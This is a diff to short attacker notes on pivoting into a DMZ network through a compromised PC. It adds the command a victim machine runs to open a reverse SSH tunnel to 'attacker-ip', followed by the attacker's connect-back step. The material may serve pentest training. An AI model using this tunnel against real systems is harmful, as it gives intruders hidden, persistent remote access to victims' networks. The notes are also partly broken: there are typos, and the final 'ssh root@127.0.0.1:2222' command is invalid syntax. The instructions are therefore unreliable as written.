@@ -4,7 +4,10 @@
 
 ## Connect to DMZ networks via compromised DMZ PC
 Create reverse SSH tunnel from compromised DMZ PC to attacker PC
-* ssh -f -N root@attacker-ip -R 2222:127.0.0.1:22 
+* In victim DZM PC: `ssh -f -N root@attacker-ip -R 2222:127.0.0.1:22`
 * -f: To run in background
 * -N: Do not execute remote command. For port forwarding.
 8 -R: Reverse
+
+Attacker can ssh to DMZ PC
+* ssh root@127.0.0.1:2222
